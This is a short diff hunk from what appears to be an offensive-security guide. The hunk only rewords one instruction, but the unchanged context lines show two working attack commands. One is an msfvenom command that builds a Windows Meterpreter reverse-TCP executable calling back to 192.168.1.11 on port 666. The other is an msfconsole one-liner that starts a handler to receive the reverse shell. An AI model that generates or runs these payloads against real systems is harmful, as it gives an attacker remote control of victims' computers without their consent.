@@ -31,7 +31,7 @@
       sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.11 LPORT=666 -f exe -o binary.exe
   
   
-- start multi-handler to recive the connection back (remmenber to input your ip adrress into LHOST=)
+- start multi-handler to recive the connection (remmenber to input your ip adrress into LHOST=)
 
       sudo msfconsole -q -x 'use exploit/multi/handler; set payload windows/meterpreter/reverse_tcp; set LHOST 192.168.1.11; set LPORT 666; exploit'
   
